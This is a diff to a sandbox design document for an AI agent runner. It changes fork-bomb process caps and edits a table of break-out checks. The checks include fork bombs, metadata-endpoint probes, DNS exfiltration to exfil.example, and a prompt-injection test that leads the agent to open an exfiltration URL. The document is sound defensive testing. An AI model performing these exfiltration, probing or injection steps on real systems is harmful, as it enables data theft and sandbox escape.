@@ -261,7 +261,7 @@ Every process the runner starts for an agent, a hook or an MCP server runs under
 |---|---|---|
 | nice | 10 | the runner's own work (RPC, pushes, health, shutdown) gets the CPU first |
 | `oom_score_adj` | 1000 | the kernel's OOM killer picks a command before the runner (0) |
-| `RLIMIT_NPROC`, soft and hard | the container's PID limit minus 256 | a fork bomb stops at the cap (`EAGAIN`, "Cannot fork") while the runner keeps 256 PIDs to answer and to stop cleanly |
+| `RLIMIT_NPROC`, soft and hard | the container's PID limit minus 256; minus 128 for the agent's own subprocess | a fork bomb stops at the cap (`EAGAIN`, "Cannot fork") while the agents keep 128 threads and the runner 128 more to answer and to stop cleanly |
 
 At start the runner reads the PID limit from the cgroup (`/sys/fs/cgroup/pids.max`, cgroup v2, else
 `/sys/fs/cgroup/pids/pids.max`, v1). `max` means the provider set none: the runner logs an error and commands
@@ -272,9 +272,16 @@ every command fail with "Cannot fork" (measured as a user id running 1,012 threa
 gives commands half of it, and the cap is never above the runner's own hard limit. It logs one
 `runner.process_limits` line with what it found and applied.
 
-The engine starts the Pi agent's subprocess (so every command the agent runs, its children), command hooks
-and MCP servers over stdio (in sessions and in Test connection) through `limit-run --nproc=<n>`
-(`@nexgile/shared/utils/child-command-wrapper`, set only by the runner). The cap is an argument because the
+The engine starts command hooks and MCP servers over stdio (in sessions and in Test connection) through
+`limit-run --nproc=<n>` (`@nexgile/shared/utils/child-command-wrapper`, set only by the runner), and the Pi
+agent's subprocess through the same wrapper with the agent's higher cap. Every bubblewrap of the runner's
+process tree then starts under the commands' cap again (`prlimit --nproc=<n>:<n> bwrap ...`, from
+`NEXGILE_SANDBOX_NPROC`, RUN-16), so each command the agent runs, and its children, are held at the commands'
+cap. Set on bubblewrap before it creates the command's user namespace, the cap counts every process of the
+user id, in that sandbox, in other sandboxes and outside: a fork bomb in one session stops at the commands'
+cap and the agents of every session can still start threads. With one cap for both, break-out check 12
+measured every session's Pi subprocess aborting while a bomb held the cap (Bun aborts when it cannot start a
+thread), and in the sandbox that also ended the bomb's command with its parent. The cap is an argument because the
 engine builds some children's environment from scratch: an MCP server over stdio gets only `HOME`, `PATH` and a
 few more, so a cap read from the environment would refuse to start it. `limit-run` runs `prlimit`, `nice` and
 `sh` by their own paths, so a command's `PATH` only has to find the command, and each step `exec`s the next:
@@ -442,6 +449,7 @@ uploads the report. OPS-05 points the same checks at staging.
 | 15 | agent | `fallocate -l 2G` on the 1 GiB volume fails; above 95% new sessions get `DISK_FULL`; allowed again within 60 s of the delete |
 | 24 | agent | requests through every port listening on 127.0.0.1 (the browser proxy among them), plain and CONNECT, with no credential and a guessed one: `407` from the browser proxy, nothing passed on (RUN-06; RUN-16's network namespace makes the connection itself fail) |
 | 25 | agent | the agent's browser opens `169.254.169.254` (refused by the runner) and `metadata.breakout.test` over HTTP and HTTPS (refused by the gateway, reason `metadata`): errors that name the host, no path in any log. Then prompt injection: it opens `https://exfil.example/?d=<marker>` as a page would tell it to; the gateway refuses it (`not_allowed`) and logs it, nothing reaches the capture server, no log line holds the query (RUN-06) |
+| 26 | terminal | in a session's terminal (a member's shell on a PTY, in bubblewrap): `ls /proc` lists at most 10 processes and none is the runner or tini; process 1's environment and the shell's hold no `NEXGILE_RUNNER_*` variable, GitHub token or `ghs_` value; `NEXGILE_SANDBOX=bwrap`; `/data/config` shows nothing (RUN-07) |
 | 28 | agent | CONNECT to `1.1.1.1`, `telnet://github.com:22`, `github.com:8443`: refused |
 | 29 | process | `x-<random>.exfil.example`: the resolver never saw the name |
 | 30 | agent | platform-api's internal routes without the runner's token: 401, none 2xx |
@@ -449,7 +457,7 @@ uploads the report. OPS-05 points the same checks at staging.
 | 32 | agent | 300 parallel tunnels: 256 open, the rest 503 `limit`; `/health` 200; a new request within 10 s after |
 | 33 | process | the gateway stopped: a command's request fails within 5 s, `/health` stays 200, works within 10 s of the restart |
 
-RUN-16 adds checks 16 to 23 and 34 to 36; RUN-07 and RUN-17 add 26 and 27.
+RUN-16 adds checks 16 to 23 and 34 to 36; RUN-17 adds 27.
 
 ## Running the checks
 
